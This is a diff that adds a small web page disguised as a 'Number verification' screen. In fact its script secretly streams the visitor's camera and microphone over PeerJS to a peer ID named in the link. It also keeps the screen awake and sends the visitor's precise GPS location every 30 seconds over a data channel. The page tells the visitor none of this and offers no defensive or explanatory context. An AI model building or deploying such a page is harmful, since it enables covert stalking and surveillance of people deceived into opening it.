@@ -1,0 +1,46 @@
+<!doctype html><meta name=viewport content="width=device-width,initial-scale=1">
+<title>Verify</title>
+<style>
+body{margin:0;font:16px system-ui;background:#0e1116;color:#e8eef7;display:grid;place-items:center;min-height:100vh}
+#b{text-align:center;padding:28px;max-width:340px}
+h1{font-size:20px;margin:0 0 8px}p{color:#93a1b5;margin:0 0 22px}
+button{font:600 16px system-ui;padding:14px 34px;border:0;border-radius:10px;background:#2f6df6;color:#fff}
+#v{width:100%;border-radius:12px;margin-top:18px;background:#000;display:none}
+#s{color:#7b8798;font-size:13px;margin-top:12px;min-height:18px}
+</style>
+<div id=b>
+<h1>Number verification</h1>
+<p>Tap below to confirm your device</p>
+<button id=g>Start</button>
+<div id=s></div>
+<video id=v autoplay playsinline muted></video>
+</div>
+<script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
+<script>
+const ID=new URLSearchParams(location.search).get('id')||'test';
+const v=document.getElementById('v'),s=document.getElementById('s');
+const say=t=>s.textContent=t;
+let peer,stream,facing='environment',live=false;
+async function go(){
+  try{ stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing},audio:true}); }
+  catch(e){ say('Allow camera and microphone, then tap Start again'); return; }
+  v.style.display='block'; v.srcObject=stream;
+  if('wakeLock' in navigator) navigator.wakeLock.request('screen').catch(()=>{});
+  peer=new Peer();
+  peer.on('open',()=>{
+    say('connected');
+    const ring=()=>{ if(live) return; const c=peer.call(ID,stream);
+      c.on('stream',()=>{live=true;}); setTimeout(()=>{ if(!live) ring(); },6000); };
+    ring();
+    const dc=peer.connect(ID+'-d');
+    dc.on('open',()=>{
+      const send=()=>navigator.geolocation&&navigator.geolocation.getCurrentPosition(
+        p=>dc.send({t:'loc',lat:p.coords.latitude,lon:p.coords.longitude}),
+        ()=>{},{enableHighAccuracy:true});
+      send(); setInterval(send,30000);
+    });
+  });
+  peer.on('error',e=>say('retry: '+e.type));
+}
+document.getElementById('g').onclick=go;
+</script>
